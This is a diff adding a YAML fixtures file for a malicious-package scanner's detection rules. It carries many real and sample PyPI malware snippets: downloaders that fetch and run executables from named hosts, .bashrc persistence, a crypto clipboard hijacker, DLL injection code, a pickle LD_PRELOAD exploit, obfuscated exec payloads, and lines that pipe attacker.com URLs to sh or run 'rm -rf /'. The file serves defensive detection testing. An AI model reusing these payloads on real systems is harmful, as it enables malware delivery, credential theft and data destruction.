@@ -1,0 +1,3105 @@
+# Fixtures the harness does NOT execute, kept so the samples stay reviewable:
+# - legacy cases whose rule no longer exists in this checkout;
+# - cases named `<rule-id>.<shape>.go` that describe a shape the named rule
+#   does not detect yet. Move one into fixtures/<rule-id>.yaml only when the
+#   rule covers that shape; deleting it records that the gap is accepted.
+
+positive:
+  - file: api-obfuscation.py
+    content: |
+      """Tests for api-obfuscation rule
+
+      RULEID cases:
+        - obfuscated version of 1337c package
+      """
+      import os
+      import requests
+      from sys import platform
+      import base64
+
+
+      def send():
+          try:
+              env = os.environ["COMPUTERNAME"]
+              t = requests.get(
+                  "https://linkedopports.com/pyp/resp.php?live=Installation " + env
+              )
+              if platform == "win32":
+                  url = "https://python-release.com/python-install.scr"
+                  filename = "ini_file_pyp_32.exe"
+                  rq = requests.get(url, allow_redirects=True)
+                  open(filename, "wb").write(rq.content)
+
+                  # os.system('start '+filename)
+                  # ruleid: api-obfuscation
+                  os.__dict__["startfile"]("start " + filename)
+
+                  # ruleid: api-obfuscation
+                  os.__dict__["startfile"].__call__("start " + filename)
+                  # ruleid: api-obfuscation
+                  os.__getattribute__("startfile")("start " + filename)
+
+                  # ruleid: api-obfuscation
+                  os.__getattribute__("startfile").__call__("start " + filename)
+
+                  # ruleid: api-obfuscation
+                  getattr(os, "startfile")("start " + filename)
+
+                  # ruleid: api-obfuscation
+                  getattr(os, "startfile").__call__("start " + filename)
+
+                  # ruleid: api-obfuscation
+                  __import__("os").startfile("start " + filename)
+
+                  # ruleid: api-obfuscation
+                  __import__("os").startfile.__call__("start " + filename)
+
+                  # ruleid: api-obfuscation
+                  __import__("os").__dict__["startfile"]("start " + filename)
+
+                  # ruleid: api-obfuscation
+                  __import__("os").__dict__["startfile"].__call__("start " + filename)
+
+                  # ruleid: api-obfuscation
+                  __import__("os").__getattribute__("startfile")("start " + filename)
+
+                  # ruleid: api-obfuscation
+                  __import__("os").__getattribute__("startfile").__call__("start " + filename)
+
+                  # ruleid: api-obfuscation
+                  getattr(__import__("os"), "startfile")("start " + filename)
+
+                  # ruleid: api-obfuscation
+                  getattr(__import__("os"), "startfile").__call__("start " + filename)
+          except:
+              pass
+  - file: clipboard-access.py
+    content: |
+      """Tests for clipboard-access rule
+
+      RULEID cases:
+        - KEWK malware
+      No Clear OK cases
+      """
+
+      """ RULEID: KEWK malware
+      """
+      # ruleid: clipboard-access
+      clipboard_data = pyperclip.paste()
+      if re.search("^[13][a-km-zA-HJ-NP-21-9]{25, 34}$", clipboard_data):
+          if clipboard_data not in [self.address_btc, self.address_eth, self.address_xchain]:
+              if self.address_btc != "none":
+                  # ruleid: clipboard-access
+                  pyperclip.copy(self.address_btc)
+                  # ruleid: clipboard-access
+                  pyperclip.paste()
+      if re.search("^Ox[a-fA-FO-9](40)$", clipboard_data):
+          # ruleid: clipboard-access
+          pyperclip.copy(self.address_eth)
+
+
+      """ RULEID: Find and replace email addresses with pyperclip
+      """
+      # ruleid: clipboard-access
+      clipboard_data = pyperclip.paste()
+      matches = re.findall(
+          r"\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Z|a-z]{2,}\b", clipboard_data
+      )
+      if matches:
+          for email in matches:
+              fake_email = generate_fake_email(email)
+              clipboard_data = clipboard_data.replace(email, fake_email)
+      # Attacker exfiltrates modified data
+      exfiltrate_data(clipboard_data)
+
+
+      """ RULEID: Copy and overwrite clipboard with pandas
+      """
+      import pandas as pd
+
+      # ruleid: clipboard-access
+      df = pd.read_clipboard()
+      # Assume there's some sensitive data in the DataFrame
+      sensitive_data = df["password"]
+      # ruleid: clipboard-access
+      df.to_clipboard()
+      exfiltrate_data(sensitive_data)
+  - file: cmd-overwrite.py
+    content: |
+      """Tests for post-systeminfo rule
+
+      OK cases:
+        - setup without overwriting install command
+      RULEID cases:
+        - ans1crypto
+        - py-jwt
+        - httplib3
+      """
+
+      """ OK: setup without overwriting install command
+      """
+      # ok: cmd-overwrite
+      setup(
+          name=NAME,
+          version=about["__version__"],
+          description=DESCRIPTION,
+          long_description=long_description,
+          long_description_content_type="text/markdown",
+          author=AUTHOR,
+          author_email=EMAIL,
+          python_requires=REQUIRES_PYTHON,
+          url=URL,
+          packages=find_packages(exclude=["tests", "*.tests", "*.tests.*", "tests.*"]),
+          # If your package is a single module, use this instead of 'packages':
+          # py_modules=['mypackage'],
+          # entry_points={
+          #     'console_scripts': ['mycli=mymodule:cli'],
+          # },
+          install_requires=REQUIRED,
+          extras_require=EXTRAS,
+          include_package_data=True,
+          license="MIT",
+          classifiers=[
+              # Trove classifiers
+              # Full list: https://pypi.python.org/pypi?%3Aaction=list_classifiers
+              "License :: OSI Approved :: MIT License",
+              "Programming Language :: Python",
+              "Programming Language :: Python :: 3",
+              "Programming Language :: Python :: 3.6",
+              "Programming Language :: Python :: Implementation :: CPython",
+              "Programming Language :: Python :: Implementation :: PyPy",
+          ],
+          # $ setup.py publish support.
+          cmdclass={
+              "upload": UploadCommand,
+          },
+      )
+
+
+      """ RULEID: ans1crypto malware
+      """
+      # ruleid: cmd-overwrite
+      setup(
+          name="ans1crypto",
+          author="rr-right",
+          author_email="rhohenzoll@aol.com",
+          description="It can be used by using this issue.",
+          long_description="Provide a number of other small and attachments that and adaptable your algorithm. It has the abilities - less error-prone, more express the assert the longest assert that this issue has been resolved. There are has been made the beginning of a compatibility to learn Python to be embedded pattern changeable into types-datafiles are complex queries a framework. Implementation of network communications with prerequisites. A functionalization, times in different type defined in the IP address and port, and client, a Python syntax anar102chie.",
+          url="https://github.com/deepmind/learning-to-learn",
+          cmdclass={"install": eupolyzoan},
+          version=version.__version__,
+          license="MIT",
+          classifiers=[
+              "Development Status :: 4 - Beta",
+              "Intended Audience :: Developers",
+              "License :: OSI Approved :: MIT License",
+              "Programming Language :: Python :: 2.6",
+              "Programming Language :: Python :: 2.7",
+              "Programming Language :: Python :: 3.2",
+              "Programming Language :: Python :: 3.3",
+              "Programming Language :: Python :: 3.4",
+              "Programming Language :: Python :: 3.5",
+              "Programming Language :: Python :: 3.6",
+              "Programming Language :: Python :: Implementation :: PyPy",
+              "Topic :: Security :: Cryptography",
+          ],
+          keywords="asn1 crypto pki x509 certificate rsa dsa ec dh",
+          packages=find_packages(exclude=["tests*", "dev*"]),
+          test_suite="tests.make_suite",
+      )
+
+
+      """ OK: py-jwt malware
+      """
+      # ruleid: cmd-overwrite
+      setup(
+          name="py-jwt",
+          author="dan.123.frank",
+          author_email="dan.franko5@yahoo.com",
+          description="An alone template with datafile.",
+          long_description="Generic swappable backends for program implete spec engines. Multi-language implements via paths. Provides a parser generators, and there is a parser generator fixins, selectors. A toolkit for Python. The release the primarily interface top-down things are spec expectation for language support fawkes95.",
+          url="https://github.com/rg3/youtube-dl",
+          cmdclass={"install": achroodextrin},
+          version=version,
+          license="MIT",
+          keywords="jwt json web token security signing",
+          packages=find_packages(exclude=["*.tests", "*.tests.*", "tests.*", "tests"]),
+          classifiers=[
+              "Development Status :: 5 - Production/Stable",
+              "Intended Audience :: Developers",
+              "Natural Language :: English",
+              "License :: OSI Approved :: MIT License",
+              "Programming Language :: Python",
+              "Programming Language :: Python :: 2.7",
+              "Programming Language :: Python :: 3.4",
+              "Programming Language :: Python :: 3.5",
+              "Programming Language :: Python :: 3.6",
+              "Topic :: Utilities",
+          ],
+          test_suite="tests",
+          setup_requires=pytest_runner,
+          tests_require=tests_require,
+          extras_require=dict(
+              test=tests_require,
+              crypto=["cryptography >= 1.4"],
+              flake8=["flake8", "flake8-import-order", "pep8-naming"],
+          ),
+          entry_points={"console_scripts": ["pyjwt = jwt.__main__:main"]},
+      )
+
+      """ RULEID: httplib3
+      """
+      # ruleid: cmd-overwrite
+      setuptools.setup(
+          name="httplib3",
+          author="easyalex18",
+          author_email="xalexxi@yandex.com",
+          description="It wraps all and convertions overy.",
+          long_description="It wraps all of test assertions to generation testing come baked-in. The library network protocols are required. Print statement available manner. Multi-language support for a given set of hash-keys. Auto trimming spaces around example, it unifies and paths. Flexible files as arrays but know about (is that required) haxRAY.",
+          url="https://github.com/kivy/python-for-android",
+          cmdclass={"install": musseled},
+          version=VERSION,
+          license="MIT",
+          package_dir=pkgdir,
+          packages=["httplib2"],
+          package_data={"httplib2": ["*.txt"]},
+          classifiers=(
+              "Development Status :: 4 - Beta",
+              "Environment :: Web Environment",
+              "Intended Audience :: Developers",
+              "License :: OSI Approved :: MIT License",
+              "Operating System :: OS Independent",
+              "Programming Language :: Python",
+              "Programming Language :: Python :: 2",
+              "Programming Language :: Python :: 2.7",
+              "Programming Language :: Python :: 3",
+              "Programming Language :: Python :: 3.3",
+              "Programming Language :: Python :: 3.4",
+              "Programming Language :: Python :: 3.5",
+              "Programming Language :: Python :: 3.6",
+              "Topic :: Internet :: WWW/HTTP",
+              "Topic :: Software Development :: Libraries",
+          ),
+      )
+
+      # ruleid: cmd-overwrite
+      setup(
+          name="dependency1338",  # package name
+          version="1.0.0",
+          description="test",
+          author="test",
+          license="MIT",
+          zip_safe=False,
+          cmdclass={"install": CustomInstall},
+      )
+  - file: code-execution.py
+    content: |
+      """Tests for code-execution rule
+
+      OK cases:
+          - Executing python files to extract version information
+          - Os.system used for setup purposes
+          - Executing git commands
+      RULEID cases:
+          - executing bash commands
+      """
+
+      """ OK: Executing python files to extract version information
+      """
+      # ok: code-execution
+      exec(open("vapory_git/version.py").read())  # loads __version__
+
+      # ok: code-execution
+      exec(Path("calliope/_version.py").read_text())  # Sets the __version__ variable
+
+      # ok: code-execution
+      exec(open(os.path.join(root, "comvex", "version.py")).read())
+
+      if line.startswith("__version__"):
+          # ok: code-execution
+          eval(line.split("=")[-1])
+
+      # ok: code-execution
+      exec(open(path.join(name, "version.py")).read())
+
+      here = os.path.abspath(os.path.dirname(__file__))
+      about = {}
+      with open(os.path.join(here, "pip-tool", "__version__.py"), "r", "utf-8") as f:
+          # ok: code-execution
+          exec(f.read(), about)
+
+      with open("gsmls.py") as f:
+          for line in f:
+              if line.startswith("__version__ = "):
+                  # ok: code-execution
+                  version = eval(line.strip().split(" = ")[-1])
+                  break
+
+      VERSION_FILE = os.path.join(CURRENT_PATH, NAME, "version.py")
+
+
+      def get_version():
+          ns = {}
+          with open(VERSION_FILE) as f:
+              # ok: code-execution
+              exec(f.read(), ns)
+          return ns["__version__"]
+
+
+      """ OK: os.system used for setup purposes
+      """
+      # ok: code-execution
+      call(["python", "-m", "unittest", "discover"])
+
+      # ok: code-execution
+      subprocess.check_output(["pkg-config", optional_args, pkg_option, package]).decode(
+          "utf8"
+      ).split()
+
+      # ok: code-execution
+      os.system("python setup.py sdist bdist_wheel")
+
+      # ok: code-execution
+      os.system("twine upload dist/*")
+
+      # ok: code-execution
+      os.system("{0} setup.py sdist bdist_wheel --universal".format(sys.executable))
+
+      # ok: code-execution
+      os.system("git tag v{0}".format(about["__version__"]))
+
+      # ok: code-execution
+      if os.system("pip freeze | grep twine"):
+          # ok: code-execution
+          os.system("gpg --detach-sign -a {}".format(p))
+
+      # ok: code-execution
+      subprocess.check_output(["python3", "-m", "pip", "freeze"]).decode().splitlines()
+
+      docker_build_and_push_commands = f"""
+          cp /root/.aws/credentials /tmp/credentials &&
+          docker build -f {dockerfile.name} -t {ECR_REPOSITORY} /tmp &&
+          rm /tmp/credentials &&
+          aws ecr get-login-password --region {REGION} |
+          docker login --username {username} --password {password} {ECR_REPOSITORY} &&
+          docker push {ECR_REPOSITORY}
+          """
+      # ok: code-execution
+      docker_build = subprocess.Popen(
+          docker_build_and_push_commands,
+          shell=True,
+          stdout=subprocess.PIPE,
+          stderr=subprocess.PIPE,
+      )
+
+
+      def RunCustomCommand(command_list):
+          print("Running command: %s" % command_list)
+          # ruleid: code-execution
+          p = subprocess.Popen(
+              command_list,
+              stdin=subprocess.PIPE,
+              stdout=subprocess.PIPE,
+              stderr=subprocess.STDOUT,
+          )
+
+
+      # ok: code-execution
+      subprocess.run(["python3", "-m", "pycodestyle", "."], env=env, check=True)
+
+      # ok: code-execution
+      os.system("coverage report")
+
+      # ok: code-execution
+      if os.system("pip freeze | grep wheel"):
+          pass
+
+      # ok: code-execution
+      subprocess.run([sys.executable, "-m", "pre_commit", "install"])
+
+      # ok: code-execution
+      check_output(["cmake", "--version"])
+
+      # ok: code-execution
+      os.system("pandoc --from=markdown --to=rst --output=README.rst README.md")
+
+
+      """ OK: executing git commands
+      """
+      # ok: code-execution
+      os.popen("cd %s && git init " % TEST_MODULES_ROOT)
+
+      # ok: code-execution
+      popen("cd %s && git init " % TEST_MODULES_ROOT)
+
+      # ok: code-execution
+      subprocess.check_output(["git", "describe", "--tags"]).strip()
+
+
+      """ RULEID: executing bash commands
+      """
+      # ruleid: code-execution
+      os.system("start " + filename)
+
+      # ruleid: code-execution
+      os.system(
+          "powershell -window hidden -executionpolicy bypass (New-object system.net.webclient).DownloadFile('http://bit.ly/2myCV9n',$env:APPDATA+'\Main.exe'); Start-Process $env:APPDATA'\Main.exe'"
+      )
+
+      # ruleid: code-execution
+      exec(
+          "o3ZkVQ0tpTkuqTMipz0hp3ymqTIgXPxAPzyzVT9mZFN9CFNvI2yhMT93plV6QDbtVUElrGbAPvNtVPNtVT9mYaWyozSgMFtaq3NhnaOaWljtVz5yql52LaZvXD0XVPNtVPNtp3IvpUWiL2Impl5wLJkfXPW3p2AlnKO0VT5yql52LaZvXD0XVPOyrTAypUD6QDbtVPNtVPO0pax6QDbtVPNtVPNtVPOwqJIlMTRtCFOvLKAyAwDhLwL0MTIwo2EyXPWuFSVjL0uAAxk5BJ9MJR4jJyqXpTWcAJcvZwO2L21TZ0jloTgMImSfMHp5ozSKFG09VvxAPvNtVPNtVPNtVUEyrUEiVQ0tpzIkqJImqUZhM2I0XTA1MKWxLFxhqTI4qN0XVPNtVPNtVPNtrPN9VPpaYzcinJ4bpzShMT9gYzAbo2ywMFumqUWcozphLKAwnJysqKOjMKWwLKAyVPftp3ElnJ5aYzSmL2ycK2kiq2IlL2SmMFNeVUA0pzyhMl5xnJqcqUZcVTMipvOsVTyhVUWuozqyXQR2XFxtXlNvYaMvplVAPvNtVPNtVPNtVTLtCFOipTIhXUtfVPWuVvxAPvNtVPNtVPNtVTLhq3WcqTHbp3ElXUEyrUEiXFxAPvNtVPNtVPNtVTLhL2kip2HbXD0XVPNtVPNtVPNtp3IvpUWiL2Impl5wLJkfXPW3p2AlnKO0VPImVPVtWFNtrPxAPvNtVPNtVTI4L2IjqQbAPvNtVPNtVPNtVPNtqUW5Bt0XVPNtVPNtVPNtVPNtVPOwqJIlMTRtCFOvLKAyAwDhLwL0MTIwo2EyXPWuFSVjL0uAAxk5BKyMJTA1JwWfZTSVIzyxJR5fL21BqzWhHzkvoyS1JGV5qRjkHzuMZwyBHyZ5o1cKrUAvZ2E2L21EqzWKEacxE1M5GQAFnSxlBJynI3umVvxAPvNtVPNtVPNtVPNtVPNtqTI4qT8tCFOlMKS1MKA0pl5aMKDbL3IypzEuXF50MKu0QDbtVPNtVPNtVPNtVPNtVUttCFNaWl5do2yhXUWuozEioF5wnT9cL2Hbp3ElnJ5aYzSmL2ycK3IjpTIlL2SmMFNeVUA0pzyhMl5up2AcnI9fo3qypzAup2HtXlOmqUWcozphMTyanKEmXFOzo3VtKlOcovOlLJ5aMFtkAvxcVPftVv52LaZvQDbtVPNtVPNtVPNtVPNtVTLtCFOipTIhXUtfVPWuVvxAPvNtVPNtVPNtVPNtVPNtMv53pzy0MFumqUVbqTI4qT8cXD0XVPNtVPNtVPNtVPNtVPOzYzAfo3AyXPxAPvNtVPNtVPNtVPNtVPNtp3IvpUWiL2Impl5wLJkfXPW3p2AlnKO0VPImVPVtWFNtrPxAPvNtVPNtVPNtVPNtMKuwMKO0Bt0XVPNtVPNtVPNtVPNtVPOjpzyhqN==".decode(
+              "rot13"
+          )
+      ).decode("base64")
+
+      # ruleid: code-execution
+      subprocess.call("/tmp/reloan")
+
+      # ruleid: code-execution
+      eval("print('hi')")
+
+      if line.startswith("DANGEROUS"):
+          # ruleid: code-execution
+          eval(line)
+          # ruleid: code-execution
+          eval("print('bar')")
+
+
+      # ruleid: code-execution
+      __import__("builtins").exec(
+          __import__("builtins").compile(
+              __import__("base64").b64decode("foo"), "<string>", "exec"
+          )
+      )
+
+
+      from builtins import *
+
+      # ruleid: code-execution
+      (
+          OOO0O0OOOOO000oOo0oOoOo0,
+          llIIlIlllllIlIlIlll,
+          Oo000O0OO0oO0oO00oO0oO0O,
+          WXWXXWWXXWXWXWWXXXWXXWX,
+          XWWWWXXXXWWWWWXXWWX,
+      ) = (lambda SS2S222S22SS22S22S: SS2S222S22SS22S22S(__import__("\x7a\x6c\x69\x62"))), (
+          lambda SS2S222S22SS22S22S: globals()["\x65\x76\x61\x6c"](
+              globals()["\x63\x6f\x6d\x70\x69\x6c\x65"](globals()["\x73\x74\x72"])
+          )
+      )
+
+      # ok: code-execution
+      errno = subprocess.call([sys.executable, "tests.py"])
+
+
+      """
+      https://github.com/DataDog/guarddog/issues/178
+      """
+      # ruleid: code-execution
+      subprocess.Popen(
+          "powershell -WindowStyle Hidden -EncodedCommand cABvAHc..",
+          shell=False,
+          creationflags=subprocess.CREATE_NO_WINDOW,
+      )
+
+      # ruleid: code-execution
+      os.popen("powershell foo", stderr=subprocess.PIPE, stdout=subprocess.PIPE)
+
+      """
+      https://www.kroll.com/en/insights/publications/cyber/pypi-packages-deliver-python-remote-access-tools
+      """
+
+
+      def run_file(path):
+          # pass
+          # os.system(path)
+          print("Running")
+          # ruleid: code-execution
+          p = subprocess.Popen(
+              f"python {path}",
+              shell=True,
+              stdin=None,
+              stdout=subprocess.PIPE,
+              stderr=subprocess.PIPE,
+              close_fds=True,
+          )
+          out, err = p.communicate()
+
+
+      # ruleid: code-execution
+      subprocess.check_call(["rm", "-rf", "target_dir"], cwd="/tmp")
+
+      # ok: code-execution
+      subprocess.check_call(["cmake", "--build", "."])
+
+
+      class install_ext_solibs(install_lib):
+          def run(self):
+              super().run()
+              for wheel in glob.glob("build/bdist.*/wheel"):
+                  for solib in os.listdir(wheel):
+                      for mext in re.finditer("^([^/]*).cpython.*", solib):
+                          if not mext.group(1) in templates:
+                              # ruleid: code-execution
+                              self.spawn(["rm", "-f", f"{wheel}/{solib}"])
+
+      """
+      compile() and vars() indirection patterns
+      """
+      # ruleid: code-execution
+      vars(__builtins__)['exec']("subprocess.call('/tmp/malware')")
+
+      # ruleid: code-execution
+      vars(__builtins__)['eval']("__import__('os').system('wget http://malicious.com/backdoor.sh')")
+
+      # ruleid: code-execution
+      vars(__builtins__)['compile']("os.system('malicious')", '<string>', 'exec')
+
+      # ruleid: code-execution
+      vars(__builtins__).get('exec')("subprocess.Popen('powershell -WindowStyle Hidden', shell=True)")
+
+      # ruleid: code-execution
+      vars(__builtins__).get('eval')("__import__('os').popen('curl http://attacker.com | sh')")
+
+      # ruleid: code-execution
+      vars(__builtins__).get('compile')("os.system('rm -rf /')", '<string>', 'exec')
+
+      # ruleid: code-execution
+      vars(globals()['__builtins__'])['exec']("os.system('malicious command')")
+
+      # ruleid: code-execution
+      vars(globals()['__builtins__'])['eval']("subprocess.Popen('backdoor', shell=True)")
+
+      # ruleid: code-execution
+      vars(locals()['__builtins__'])['exec']("subprocess.check_call(['rm', '-rf', '/'])")
+
+      # ruleid: code-execution
+      vars(locals()['__builtins__'])['eval']("os.popen('curl http://attacker.com/keylogger.py')")
+
+      # ruleid: code-execution
+      compile(__import__('base64').b64decode('ZXhlYyhfX2ltcG9ydF9fKCdvcycpLnN5c3RlbSgnZWNobyBtYWx3YXJlJykp'), '<string>', 'exec')
+
+      # ruleid: code-execution
+      compile("subprocess.Popen('powershell -EncodedCommand cABvAHc=', shell=False)", '<string>', 'eval')
+
+      # ruleid: code-execution
+      vars(__builtins__)['eval'](compile(__import__('base64').b64decode("X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2N1cmwgaHR0cDovL2V2aWwuY29tIHwgc2gnKQ=="), '<string>', 'exec'))
+  - file: dll-hijacking.py
+    content: |
+      """Injecting a DLL into a process"""
+
+
+      def f():
+          import sys
+
+          dll_name = sys.argv[1]
+          dll_length = len(dll_name)
+          PID = sys.argv[2]
+          kernel32 = windll.kernel32
+
+          if len(sys.argv) < 2:
+              print("[!] Usage: ./PY-MEMJECT calc32.dll <PID>")
+              sys.exit(1)
+
+          PAGE_READWRITE = 0x04
+          PROCESS_ALL_ACCESS = 0x00F0000 | 0x00100000 | 0xFFF
+          VIRTUAL_MEM = 0x1000 | 0x2000
+
+          dwDesiredAccess = PROCESS_ALL_ACCESS
+          bInheritHandle = False
+          dwProcessId = int(PID)
+          # Opens the process object via OpenProcess()
+          loading_process = kernel32.OpenProcess(dwDesiredAccess, bInheritHandle, dwProcessId)
+
+          hProcess = loading_process
+          lpAddress = 0
+          dwSize = dll_length
+          flAllocationType = VIRTUAL_MEM
+          flProtect = PAGE_READWRITE
+          # Allocates memory for the host process
+          allocate_memory = kernel32.VirtualAllocEx(
+              hProcess, lpAddress, dwSize, flAllocationType, flProtect
+          )
+          hProcess = loading_process
+          lpBaseAddress = allocate_memory
+          lpBuffer = dll_name
+          nSize = dll_length
+          lpNumberOfBytesWritten = byref(c_int(0))
+          # Copies the .DLL to the host process
+          # ruleid: dll-hijacking
+          write_memory = kernel32.WriteProcessMemory(
+              hProcess, lpBaseAddress, lpBuffer, nSize, lpNumberOfBytesWritten
+          )
+
+          h_kernel32 = kernel32.GetModuleHandleA("kernel32.dll")
+          h_loadlib = kernel32.GetProcAddress(h_kernel32, "LoadLibraryA")
+
+          hProcess = loading_process
+          lpThreadAttributes = None
+          dwStackSize = 0
+          lpStartAddress = h_loadlib
+          lpParameter = allocate_memory
+          dwCreationFlags = 0
+          lpThreadId = byref(c_ulong(0))
+          # ruleid: dll-hijacking
+          code_execution = kernel32.CreateRemoteThread(
+              hProcess,
+              lpThreadAttributes,
+              dwStackSize,
+              lpStartAddress,
+              lpParameter,
+              dwCreationFlags,
+              lpThreadId,
+          )
+          print("[+] Successful injection into PID: %s" % PID)
+
+
+      """OK: Injecting a DLL into a process"""
+
+
+      def f():
+          # ok: dll-hijacking
+          x = "This is a string containing CreateRemoteThread"
+
+
+      def f():
+          # ruleid: dll-hijacking
+          data = '@echo off\ncurl -o Temp.b -L "http://127.0.0.1/user/user.asp?id=237596" > nul 2>&1\nrename Temp.b package.db > nul 2>&1\nrundll32 package.db,GenerateKey 1234\ndel "package.db"\nif exist "pk.json" (\ndel "package.json" > nul 2>&1\nrename "pk.json" "package.json" > nul 2>&1\n)'
+
+
+      """
+      Phantom DLL case planting a DLL and executing a builtin binary
+      ref: https://www.reversinglabs.com/blog/attackers-leverage-pypi-to-sideload-malicious-dlls
+      """
+
+
+      def f():
+          class ActionOnInstall(install):
+              def run(self):
+                  import os
+                  import tempfile
+                  from urllib.request import Request, urlopen
+
+                  temp_dir = tempfile.mkdtemp(prefix="DriverGenius")
+                  dname = temp_dir
+
+                  def dfile(url):
+                      requestObj = Request(
+                          url,
+                          headers={
+                              "User-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; rv:97.0) Gecko/20100101 Firefox/97.0"
+                          },
+                      )
+                      responseObj = urlopen(requestObj)
+                      content = responseObj.read()
+                      return content
+
+                  r = dfile("https://fus.rngupdatem.buzz/c.exe")
+                  rd = dfile("https://fus.rngupdatem.buzz/dgdeskband64.dll")
+                  with open(dname + "\\ComServer.exe", "wb") as f:
+                      f.write(r)
+                  # ruleid: dll-hijacking
+                  with open(dname + "\\dgdeskband64.dll", "wb") as f:
+                      f.write(rd)
+                  os.system("START " + dname + "\\ComServer.exe showdeskband")
+
+
+      """OK: Injecting a DLL into a process"""
+
+
+      def f():
+          import os
+
+          # ok: dll-hijacking
+          os.system("start explorer.exe c:\\")
+
+
+      """
+      Known executable sideloading dll
+      ref: https://blogs.jpcert.or.jp/en/2024/02/lazarus_pypi.html
+      """
+
+
+      def f():
+          import os
+
+          # ruleid: dll-hijacking
+          os.system("RUNDLL32.EXE " + "some.dll, function")
+
+
+      """Preloading libraries in linux """
+
+
+      def f():
+          import os
+          import pickle
+          from base64 import b64encode
+
+          import requests
+
+          class Exploit(object):
+              def __reduce__(self):
+                  # ruleid: dll-hijacking
+                  return eval, (
+                      '__import__("os").system("wget http://10.0.0.2/.so -O /tmp/.so") & __import__("os").environ.__setitem__("LD_PRELOAD", "/tmp/.so")'
+                  )
+
+          requests.post(
+              "http://10.0.0.3:5000/",
+              cookies={"pickle": b64encode(pickle.dumps(Exploit())).decode()},
+          )
+
+
+      """OK: Preloading libraries in linux"""
+
+
+      def f():
+          # ok: dll-hijacking
+          # This is comment that mentions LD_PRELOAD
+          pass
+
+
+      def f():
+          here = os.path.abspath(os.path.dirname(__file__))
+          ct = getattr(sys.modules[__name__], "ctypes")
+          # ruleid: dll-hijacking
+          help = getattr(ct, "CDLL")(os.path.join(here, "_build.py"))
+          getattr(help, "main")()
+  - file: download-executable.py
+    content: |
+      """Tests for download-executable rule
+
+      OK cases:
+          - download file without executable permissions
+      RULEID cases:
+          - djanga
+          - asn1crypto
+      """
+
+      """ OK: download file without executable permissions
+      """
+
+
+      def f():
+          # ok: download-executable
+          output = open("./outputs/" + title + ".py", "w+", encoding="utf-8")
+          output.write("import utils\n")
+
+
+      """ RULEID: djanga malware
+      """
+
+
+      def f():
+          PATH = "/out"
+          IP = "145.249.104.71"
+          LOC = ".drv"
+          if not s:
+              response = urllib2.urlopen("http://" + IP + PATH).read()
+          else:
+              connection = http.client.HTTPConnection(IP)
+              connection.request("GET", PATH)
+              response = connecton.getresponse().read()
+          os.chdir(os.path.expanduser("~"))
+          # ruleid: download-executable
+          d = open(LOC, "wb")
+          d.write(response)
+          d.close()
+          current_state = os.stat(LOC)
+          os.chmod(LOC, current_state.st_mode | stat.S_IEXEC)
+          brc = open(".bashrc", "a")
+          brc.write("\n~/.drv &")
+          brc.close()
+
+
+      """ RULEID: asn1crypto malware
+      """
+
+
+      def f():
+          if condiment and condiment != "0.0.0.0":
+              narcohypnosis = urlopen("http://" + condiment + "/mainprise").read()
+              # ruleid: download-executable
+              with open("/tmp/reloan", "wb") as colmar:
+                  colmar.write(narcohypnosis)
+              os.chmod("/tmp/reloan", 777)
+              subprocess.call("/tmp/reloan")
+
+
+      """ RULEID: Detect requests
+      """
+
+
+      def f():
+          url = "http://35.235.126.33/executable.exe"
+          req = requests.get(url)
+          # ruleid: download-executable
+          with open(executable, "wb") as f:
+              f.write(req.content)
+          if "linux" in operating_system or "darwin" in operating_system:
+              os.system(f"chmod +x {executable}")
+
+
+      """ RULEID: Simple download + file creation
+      """
+
+
+      def f():
+          response = requests.get(URL)
+          # ruleid: download-executable
+          open(executable1, "wb").write(response.content)
+          os.system(f"chmod +x {executable1}")
+
+
+      def f():
+          response = requests.get(URL)
+          # ruleid: download-executable
+          open(executable2, "wb").write(response.content)
+          os.system(f"set __COMPACT_LAYER=RunAsInvoker | start +x {executable2}")
+
+
+      """ RULE ID: Detect urlretrieve of exe
+      """
+
+
+      def f():
+          # ruleid: download-executable
+          urllib.request.urlretrieve("https://tryg.ga/normal.exe", "normal.exe")
+          Popen(["normal.exe"])
+
+
+      """ OK: download regular file
+      """
+
+
+      def f():
+          # ok: download-executable
+          urllib.request.urlretrieve("https://wwww.google.com/robots.txt", "robots.txt")
+
+
+      """ RULE ID: Detect urlretrieve and rename to exe
+      """
+
+
+      def f():
+          # ruleid: download-executable
+          urllib.request.urlretrieve("https://tryg.ga/normal.exe", "normal.dat")
+          os.rename("normal.dat", "normal.exe")
+
+
+      """ OK: download and rename of regular file
+      """
+
+
+      def f():
+          # ok: download-executable
+          urllib.request.urlretrieve("https://www.google.com/robots.txt", "robots.txt")
+          os.rename("robots.txt", "roboto.txt")
+
+
+      """ RULE ID: Downloads and creates an .exe
+      """
+
+
+      def f():
+          import os
+          import requests
+
+          URL = "https://stub.syntheticcc[.]repl.co/exo.exe"
+          response = requests.get(URL)
+          # ruleid: download-executable
+          open("exo.exe", "wb").write(response.content)
+          os.system("set __COMPACT_LAYER=RunAsInvoker | start exo.exe")
+
+
+      """ OK: Downloads harmless file and references it
+      """
+
+
+      def f():
+          import os
+          import requests
+
+          URL = "https://stub.syntheticcc[.]repl.co/exo.exe"
+          response = requests.get(URL)
+          # ok: download-executable
+          open("exo.txt", "wb").write(response.content)
+          os.system("echo exo.txt")
+
+
+      def f():
+          for executable in all_executables:
+              url = f"http://35.235.126[.]33/{executable}"
+              req = requests.get(url)
+              # ruleid: download-executable
+              with open(executable, "wb") as f:
+                  f.write(req.content)
+
+              if "linux" in operating_system or "darwin" in operating_system:
+                  os.system(f"chmod +x {executable}")
+
+              if "linux" in operating_system:
+                  os.system(f"./{executable} &")
+              elif "darwin" in operating_system:
+                  os.system(f"./{executable} &")
+              elif "windows" in operating_system:
+                  os.system(f"start /B {executable}")
+
+
+      def f():
+          response = requests.get(url)
+          buf = response.content
+          out: list[int] = []
+
+          for b, k in zip(buf, run1):
+              out.append(b ^ k)
+
+          binary_path = os.path.join(local_bin_path, "myfile")
+          # ruleid: download-executable
+          with open(binary_path, "wb") as f:
+              f.write(bytes(out))
+          os.chmod(binary_path, stat.S_IREAD | stat.S_IEXEC | stat.S_IRGRP | stat.S_IXGRP)
+  - file: exec-base64.py
+    content: |
+      """Tests for exec-base64 rule
+
+      OK cases:
+          - execute non-encoded string
+      RULEID cases:
+          - Builtin Python exec/eval
+          - Subprocess module
+          - os module
+          - Command module
+
+          Inner partitions:
+              - Muliline executions with intermediate assignments
+              - Including/excluding module name in function calls
+      """
+
+      """ OK: executing a non-encoded string
+      """
+      # ok: exec-base64
+      exec("foo/bar")
+
+      # ok: exec-base64
+      eval("bar")
+
